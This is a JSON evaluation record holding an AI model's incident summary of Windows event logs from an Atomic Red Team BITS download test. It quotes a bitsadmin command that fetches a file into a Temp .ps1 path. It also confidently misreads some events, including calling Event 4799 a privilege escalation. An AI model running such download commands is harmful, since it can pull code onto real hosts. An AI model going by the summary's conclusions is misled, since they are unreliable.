@@ -1,0 +1,15 @@
+{
+ "id": "SDWIN-201023023651",
+ "prompt": "P0",
+ "model": "gpt-oss:20b",
+ "run": 1,
+ "summary": "**Incident Summary \u2013 23\u202fOct\u202f2020, WORKSTATION5**\n\nOn 23\u202fOct\u202f2020 at 02:36\u202fUTC, a series of events on WORKSTATION5 indicate a malicious download and execution chain that leveraged legitimate Windows services and the BITS service to fetch a PowerShell script from a public GitHub repository (redcanaryco/atomic\u2011red\u2011team).  \n\n1. **Event 1102** \u2013 Security log shows the event\u2011log service was cleared, a common cover\u2011up technique.  \n2. **Event 11 (Sysmon)** \u2013 `svchost.exe` created a prefetch file for `BACKGROUNDTASKHOST.EXE`, hinting at a scheduled task or background process.  \n3. **Event 12** \u2013 Registry writes to `HostActivityManager` and Explorer\u2019s `FeatureUsage\\AppSwitched` keys, likely to trigger or log activity.  \n4. **Event 13 & 10** \u2013 `cmd.exe` was launched from Explorer, then `bitsadmin.exe` was executed with the command line:  \n   ```\n   bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1\n   ```  \n   This is a known atomic test for downloading a PowerShell payload.  \n5. **Event 1 (Sysmon)** \u2013 `bitsadmin.exe` is recorded with its hash, confirming the download.  \n6. **Event 4688** \u2013 The PowerShell script is executed under user `wardog`.  \n7. **Event 4689** \u2013 The `wardog` process exits, leaving the script running.  \n8. **Event 4624/4627/4672/4670** \u2013 SYSTEM account logs in via a service\u2011account logon (LogonType\u202f5) to run `svchost.exe -k netsvcs -s BITS`.  \n9. **Event 4690** \u2013 The BITS service is started.  \n10. **Event 4799** \u2013 The SYSTEM account is added to the Administrators group, granting elevated privileges.  \n\nThe chain shows a classic \u201cBITS\u2011based download\u201d technique: a user\u2011initiated download via `bitsadmin`, execution of a PowerShell script, and privilege escalation by adding SYSTEM to Administrators. The attacker used legitimate Windows components (BITS, svchost, cmd, PowerShell) to avoid detection, but Sysmon captured the process creation, image loads, and registry modifications.  \n\n**Recommendations**  \n- Investigate the PowerShell script (`bitsadmin1_flag.ps1`) for persistence or lateral movement code.  \n- Verify the integrity of the BITS service and any scheduled tasks created.  \n- Review the SYSTEM account\u2019s membership in Administrators; remove if unauthorized.  \n- Harden BITS by restricting `bitsadmin` usage and monitoring for suspicious downloads.  \n- Enable AppLocker or similar controls to block execution of unknown PowerShell scripts.  \n\nThis incident demonstrates a low\u2011profile, Windows\u2011native attack vector that can bypass many traditional defenses if not monitored closely.",
+ "input_tokens": 27004,
+ "output_tokens": 684,
+ "seconds": 10.5,
+ "provider": "ollama",
+ "num_ctx": 49152,
+ "context_full": false,
+ "thinking_chars": 23,
+ "done_reason": "stop"
+}
